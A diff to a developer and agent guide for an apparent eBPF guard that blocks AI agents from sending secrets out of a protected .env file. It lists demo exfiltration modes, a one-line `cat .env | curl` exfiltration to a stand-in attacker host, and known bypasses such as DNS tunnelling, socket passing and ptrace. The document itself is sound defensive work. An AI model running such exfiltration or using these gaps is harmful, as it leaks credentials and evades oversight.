@@ -24,15 +24,15 @@ README.md          human front door: what it is, quick start
 AGENTS.md          this file: rules for agents and developers
 CONTEXT.md         history, current state, roadmap (hand this to a new agent)
 ARCHITECTURE.md    the four contracts, hooks, design decisions, known gaps
-docs/              TROUBLESHOOTING.md, solo-notes.md, presentation/ (runbook, demo-day, solo run sheet, judge Q&A)
+docs/              ROADMAP_10X.md, TROUBLESHOOTING.md, solo-notes.md, presentation/ (runbook, demo-day, solo run sheet, judge Q&A)
 policy/            policy.example.toml (copy to policy.toml, which is gitignored)
 guard/             guard.py (loader), policy.py (Contract 2), events.py (decoder)
 guard/bpf/         sg_common.h (Contract 1), syscallguard.bpf.c (hooks)
 bridge/            bridge.py: stdin JSON lines -> WebSocket, with SNAPSHOT and --fake
 dashboard/         Electron + React + Vite + TypeScript app (own README, docs/)
-demo/              agent.py, internal_api.py, attacker.py, reset.sh, solo-policy.toml, project/ (fake .env)
+demo/              agent.py, internal_api.py, attacker.py, reset.sh, up.sh, solo-policy.toml, REAL_AGENT.md, project/ (fake .env)
 tests/             test_policy.py, test_events.py, test_bridge.py (unprivileged); attack_matrix.py (root, VM)
-scripts/           check_env.sh, lsm_smoke_test.py
+scripts/           check_env.sh, lsm_smoke_test.py, learn_allowlist.py
 ```
 
 ## Contracts are law
@@ -82,9 +82,8 @@ npm run demo                                                # self-contained, la
 # Demo (VM, except attacker which runs on the host)
 python3 demo/internal_api.py --port 8080
 python3 demo/attacker.py --port 9999                        # host laptop
-python3 demo/agent.py --mode direct|curl|b64|ipv6|udp|preconnect --env demo/project/.env \
+python3 demo/agent.py --mode direct|curl|b64|ipv6|udp|preconnect|sendtolie --env demo/project/.env \
   --attacker 192.168.122.1 --port 9999 --api http://127.0.0.1:8080
-  # udp and preconnect are NOT BLOCKED until hook C (socket_sendmsg) exists
 demo/reset.sh
 
 # Tests
@@ -128,11 +127,13 @@ Known gaps. Do NOT claim to block these, and do NOT silently try to fix them out
 
 - Sibling pipelines: `cat .env | curl -d @- attacker`
 - Writing the secret to a file that another, untagged process sends later
-- Exfil to an allowlisted destination
+- Exfil to an allowlisted destination (GitHub and package registries included, if allowed)
 - DNS tunnelling through the allowed local resolver
-- `AF_UNIX` / local IPC relays
+- `AF_UNIX` / local IPC relays, including passing a connected socket to an untagged process (`SCM_RIGHTS`)
 - `ptrace` into untagged processes
 - Root attackers
 - A process whose thread-group leader exits while worker threads keep running (tag removed early)
 - An editor that saves `.env` by rename gives it a new inode; the guard reads the inode once at startup, so protection lapses until restart
-- UDP `sendto` and "connect before reading, send after" are **not blocked** until hook C (`socket_sendmsg`) is implemented
+- io_uring sends are **unverified**: claim neither that they are blocked nor that they get through
+
+A side effect, not a gap: a tagged process that resolves names through anything other than the `127.0.0.53` stub has its DNS blocked.
